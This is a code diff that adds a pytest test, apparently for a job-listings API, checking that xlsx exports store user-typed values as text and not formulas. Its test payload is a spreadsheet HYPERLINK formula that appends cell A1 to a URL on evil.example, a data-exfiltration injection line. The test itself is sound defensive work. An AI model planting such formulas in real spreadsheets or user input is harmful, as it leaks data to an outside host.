@@ -541,3 +541,27 @@ class TestEmptyResults:
 
         assert response.status_code == 400
         assert "No records match" in response.json()["detail"]
+
+
+class TestFormulaInjection:
+    """A value typed by a user/candidate must never become an Excel formula."""
+
+    def test_xlsx_cells_starting_with_equals_are_text(self, client, user):
+        payload = {
+            "company_name": '=HYPERLINK("https://evil.example/?x="&A1,"Open")',
+            "position": "=1+1",
+            "description": "d",
+            "required_skills": "",
+            "required_experience": "",
+        }
+        assert client.post("/api/jobs", json=payload, headers=user["headers"]).status_code == 201
+        response = client.post(
+            "/api/exports",
+            headers=user["headers"],
+            json={"resource": "jobs", "filters": {}, "columns": ["company", "position"], "format": "xlsx"},
+        )
+        assert response.status_code == 200
+        ws = load_workbook(io.BytesIO(response.content)).active
+        company, position = ws["A2"], ws["B2"]
+        assert company.data_type == "s" and company.value == payload["company_name"]
+        assert position.data_type == "s" and position.value == "=1+1"
